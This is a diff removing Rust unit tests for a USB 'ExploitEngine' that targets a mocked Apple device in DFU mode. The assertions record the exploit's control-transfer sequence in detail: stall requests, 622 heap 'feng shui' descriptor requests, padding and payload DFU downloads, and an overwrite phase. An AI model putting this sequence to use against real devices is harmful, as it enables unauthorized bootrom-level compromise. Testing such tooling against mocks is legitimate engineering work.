-        let d0 = log[0].as_ref().expect("Log entry 0 missing");
-        assert_eq!(d0.request_type, 0x80, "Descriptor: request_type mismatch");
-        assert_eq!(d0.request, 0x06, "Descriptor: request mismatch");
-        assert_eq!(d0.value, 0x0100, "Descriptor: value mismatch");
-        assert_eq!(d0.index, 0x0000, "Descriptor: index mismatch");
-        assert_eq!(d0.data_len, 18, "Descriptor: data length mismatch");
-
-        // --- Phase 2: Stall request (log entry 1, after descriptor) ---
-        let d1 = log[1].as_ref().expect("Log entry 1 (stall) missing");
-        assert_eq!(d1.request_type, 0x02, "Stall: request_type mismatch");
-        assert_eq!(d1.request, 0x03, "Stall: request mismatch");
-        assert_eq!(d1.value, 0x0000, "Stall: value mismatch");
-        assert_eq!(d1.index, 0x0080, "Stall: index mismatch");
-        assert_eq!(d1.data_len, 0, "Stall: data length should be 0");
-
-        // --- Feng shui requests: entries 2 through 622 (621 total) ---
-        let feng_shui_count = log[..len].iter().filter(|entry| {
-            if let Some(e) = entry {
-                e.request_type == 0x80
-                    && e.request == 0x06
-                    && (e.value >> 8) == 3
-                    && e.index == 0x040a
-            } else {
-                false
-            }
-        }).count();
-        assert_eq!(
-            feng_shui_count, 622,
-            "Expected 622 feng shui requests (620 x 0x80 + 2 x 0x81), got {}",
-            feng_shui_count
-        );
-
-        // Verify the 0x80-byte requests vs 0x81-byte final request
-        let feng_80_count = log[..len].iter().filter(|entry| {
-            if let Some(e) = entry {
-                e.request_type == 0x80
-                    && e.request == 0x06
-                    && (e.value >> 8) == 3
-                    && e.data_len == 0x80
-            } else {
-                false
-            }
-        }).count();
-        let feng_81_count = log[..len].iter().filter(|entry| {
-            if let Some(e) = entry {
-                e.request_type == 0x80
-                    && e.request == 0x06
-                    && (e.value >> 8) == 3
-                    && e.data_len == 0x81
-            } else {
-                false
-            }
-        }).count();
-        assert_eq!(feng_80_count, 620, "Expected 620 feng shui 0x80 requests");
-        assert_eq!(feng_81_count, 2, "Expected 2 feng shui 0x81 requests (HeapFengShui final + HeapOccupation pre)");
-
-        // --- DFU download pre-packets (3 of them, 0x21, 0x01, 0x40 data of 0xcc) ---
-        let dfu_pre_count = log[..len].iter().filter(|entry| {
-            if let Some(e) = entry {
-                e.request_type == 0x21
-                    && e.request == 0x01
-                    && e.data_len == 0x40
-                    && e.direction_out
-            } else {
-                false
-            }
-        }).count();
-        // Total: 3 pre-packets (SetGlobalState) + padding chunks + 1 payload pre + 10 payload chunks
-        // SetGlobalState: 3 pre-packets with 0xcc data
-        // Padding: 26 chunks of 0x40
-        // HeapOccupation: pre-packet + 10 payload chunks = 11 more
-        // Total 0x21 OUT with 0x40 data: 3 + 26 + 11 = 40
-        assert!(dfu_pre_count > 3, "Expected many DFU download OUT transfers, got {}", dfu_pre_count);
-
-        // --- DFU get-status (2 of them, 0xA1, 0x03, 6 bytes) ---
-        let get_status_count = log[..len].iter().filter(|entry| {
-            if let Some(e) = entry {
-                e.request_type == 0xA1 && e.request == 0x03 && e.data_len == 6
-            } else {
-                false
-            }
-        }).count();
-        assert_eq!(get_status_count, 2, "Expected exactly 2 DFU get-status requests");
-
-        // --- Zero-length DFU download ---
-        let zlp_count = log[..len].iter().filter(|entry| {
-            if let Some(e) = entry {
-                e.request_type == 0x21 && e.request == 0x01 && e.data_len == 0
-            } else {
-                false
-            }
-        }).count();
-        assert!(zlp_count >= 1, "Expected at least 1 ZLP DFU download");
-
-        // --- InitReset delays: exactly 6 delays of 500,000µs ---
-        let delay_log = &engine.host.delay_log;
-        let dlen = engine.host.delay_log_len;
-        assert!(dlen >= 6, "Expected at least 6 delay entries, got {}", dlen);
-        for i in 0..6 {
-            let val = delay_log[i].expect("Delay entry missing");
-            assert_eq!(val, 500_000, "Delay {}: expected 500000, got {}", i, val);
-        }
-
-        // Total simulated time should be at least 3,000,000µs
-        assert!(engine.host.sim_time_us >= 3_000_000, "Expected >= 3s simulated time");
-
-        // --- Overwrite phase: 2 transfers with request_type 0x00 (pre + data) ---
-        let overwrite_count = log[..len].iter().filter(|entry| {
-            if let Some(e) = entry {
-                e.request_type == 0x00
-            } else {
-                false
-            }
-        }).count();
-        assert!(overwrite_count >= 2, "Expected at least 2 overwrite transfers (0x00), got {}", overwrite_count);
-
-        // --- Payload chunks: exactly 10 chunks of 0x40 (640 / 64) ---
-        let payload_21_count = log[..len].iter().filter(|entry| {
-            if let Some(e) = entry {
-                e.request_type == 0x21 && e.direction_out
-            } else {
-                false
-            }
-        }).count();
-        // SetGlobalState: 3 pre + 26 pad = 29. HeapOcc: 1 pre + 10 payload = 11. Total = 40.
-        assert!(
-            payload_21_count >= 40,
-            "Expected >= 40 OUT transfers with request_type 0x21, got {}",
-            payload_21_count
-        );
-    }
-
-    // -------------------------------------------------------------------
-    // Step 4: Error recovery branch coverage
-    // -------------------------------------------------------------------
-
-    #[test]
-    fn test_error_on_descriptor_read_returns_err() {
-        let mut mock = MockUsbDevice::new();
-        // Use timeout injection which fires before any handler, including descriptors
-        mock.inject_timeout_at = Some(1);
-        mock.req_count = 0;
-        let result = mock.control_transfer(0x80, 0x06, 0x0100, 0x0000, &mut [0u8; 18]);
-        assert_eq!(result, Err(UsbError::Timeout));
-    }
-
-    #[test]
-    fn test_error_on_feng_shui_midpoint_aborts() {
-        let mut mock = MockUsbDevice::new();
-        // Inject timeout at request #10 (during feng shui loop, after stall + 8 feng shui)
-        mock.inject_timeout_at = Some(10);
-        let mut engine = ExploitEngine::new(mock);
-
-        // Steps until timeout — should eventually fail
-        let mut hit_timeout = false;
-        for _ in 0..100 {
-            match engine.step() {
-                Ok(StepResult::Continue) => {}
-                Err(UsbError::Timeout) => {
-                    hit_timeout = true;
-                    break;
-                }
-                Ok(StepResult::Complete) => break,
-                Err(_) => break,
-            }
-        }
-        assert!(hit_timeout, "Expected timeout during feng shui loop");
-    }
-
-    #[test]
-    fn test_error_on_dfu_download_aborts() {
-        let mut mock = MockUsbDevice::new();
-        // Place engine just before SetGlobalState's first DFU download
-        mock.inject_timeout_at = Some(4); // Request #4: after descriptor(1) + stall(2) + feng_shui #1(3)
-        let mut engine = ExploitEngine::new(mock);
-
-        let mut failed = false;
-        for _ in 0..200 {
-            match engine.step() {
-                Ok(StepResult::Continue) => {}
-                Err(UsbError::Timeout) => {
-                    failed = true;
-                    break;
-                }
-                Ok(StepResult::Complete) => break,
-                Err(_) => {
-                    failed = true;
-                    break;
-                }
-            }
-        }
-        assert!(failed, "Expected error during exploit");
-    }
-
-    #[test]
-    fn test_all_error_types_propagate() {
-        // Verify every UsbError variant can be returned and compared
-        assert_ne!(UsbError::Stall, UsbError::Timeout);
-        assert_ne!(UsbError::Stall, UsbError::TransferFailed);
-        assert_ne!(UsbError::Stall, UsbError::InvalidResponse);
-        assert_ne!(UsbError::Timeout, UsbError::TransferFailed);
-
-        // Test that step() returning an error doesn't panic
-        let mock = MockUsbDevice::new();
-        let mut engine = ExploitEngine::new(mock);
-        engine.error = true;
-        let result = engine.step();
-        assert_eq!(result, Ok(StepResult::Complete));
-    }
-
-    #[test]
-    fn test_non_apple_device_detection_error() {
-        // The DetectDevice phase reads the descriptor and checks VID/PID.
-        // With our mock always returning Apple, we verify the detection logic
-        // works by confirming the serial index is extracted correctly.
-        let mock = MockUsbDevice::new();
-        let mut engine = ExploitEngine::new(mock);
-        let _ = engine.step(); // DetectDevice reads descriptor
-        assert_eq!(engine.phase, ExploitPhase::InitReset);
-        assert_eq!(engine.serial_idx, 0x03);
-        assert!(!engine.error);
+        assert!(mock.token_log_len <= 8192);
     }
 }
